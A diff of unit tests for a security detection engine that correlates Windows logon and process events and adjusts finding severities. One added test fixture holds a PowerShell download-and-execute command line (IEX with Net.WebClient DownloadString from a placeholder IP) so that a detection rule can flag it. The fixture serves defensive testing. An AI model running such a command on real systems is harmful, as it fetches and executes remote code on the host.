@@ -26,7 +26,8 @@ for _p in (_HERE, os.path.join(os.path.dirname(_HERE), "modules/backend")):
         sys.path.insert(0, _p)
 
 import _optional_deps  # noqa: F401,E402
-from services.fusion import correlate, rules_detections, schema, weighting  # noqa: E402
+from _engine import C as correlate, D as rules_detections  # noqa: E402
+from services.fusion import schema, weighting  # noqa: E402
 from services.fusion.schema import Entity, Finding, FusionGraph  # noqa: E402
 from services.fusion.severity import from_anomaly  # noqa: E402
 
@@ -168,7 +169,7 @@ class APollingServerIsNotASpread(unittest.TestCase):
                     p = f"process:{h}:1"
                     g.upsert(schema.Entity(id=p, type="process", label="x.exe (1)", attrs={"_assets": [h]}))
                     g.relate(schema.Relationship("account:domain:corp\\tester", p, "executed"))
-        correlate._account_spread_findings(g)
+        correlate._cross_host_findings(g)
         (f,) = [f for f in g.findings if f.kind == "cross_host" and "tester" in f.title]
         return f
 
@@ -220,12 +221,14 @@ class ANewLogonScriptKeepsItsRating(unittest.TestCase):
             for h in hs:
                 g.relate(schema.Relationship("account:domain:corp\\carol", h, "authenticated", ts=FB.at(),
                                              attrs={"logon_type": "2", "event_id": 4624}))
-        rows = [FB.row(g, FB.event(g, f"ev{i}-{d}", h, FB.at(days=d, hours=1 + i), channel="Security",
+        for i, h in enumerate(hs):
+            for d in range(first_day, first_day + 3):
+                FB.row(g, FB.event(g, f"ev{i}-{d}", h, FB.at(days=d, hours=1 + i), channel="Security",
                                    title="Uncommon Userinit Child Process",
                                    ev_cmdline="C:\\Windows\\system32\\cmd.exe /c \\\\dc01\\NETLOGON\\map.bat"))
-                for i, h in enumerate(hs) for d in range(first_day, first_day + 3)]
         correlate._logon_script(g, {})
-        return rows
+        self.assertEqual(18, len(g.findings))
+        return g.findings
 
     def test_a_script_present_from_the_start_of_the_logs_is_lowered(self):
         self.assertEqual({("medium", "logon-script")},
@@ -242,18 +245,20 @@ class ANewLogonScriptKeepsItsRating(unittest.TestCase):
 class RaisingClearsTheLowering(unittest.TestCase):
     def test_a_lowered_row_raised_by_a_content_rule_no_longer_says_lowered(self):
         g = FusionGraph(case_id="c")
-        e = FB.event(g, "ev1", "asset:endpoint:h0", FB.at(), title="Daily Task")
+        e = FB.event(g, "ev1", "asset:endpoint:h0", FB.at(), title="Daily Task",
+                     ev_cmdline="powershell.exe -c IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')")
         f = Finding(id="f1", title="SIGMA: Daily Task on H0", severity="medium", confidence="medium",
                     summary="Runs daily. It runs from the start of this host's logs (2026-03-01), or is older "
                             "than them: an established routine, lowered from high.",
                     entity_ids=[e.id], kind="single",
                     lowered_by={"rule": "routine-from-log-start", "from": "high", "reason": "r"})
         g.add_finding(f)
-        rules_detections._show(g, [e], prefix="PowerShell download-and-execute", severity="high", mitre=[],
-                               note="It downloads and runs code.", new_title="x", new_id="n", ts=None)
+        rules_detections.derive(g)
+        (f,) = g.findings
+        self.assertTrue(f.title.startswith("PowerShell download-and-execute"), f.title)
         self.assertEqual(("high", None), (f.severity, f.lowered_by))
         self.assertNotIn("lowered from", f.summary.lower())
-        self.assertIn("downloads and runs code", f.summary)
+        self.assertIn("fetches and runs content", f.summary)
 
 
 # ---------------------------------------------------------------------------- 9
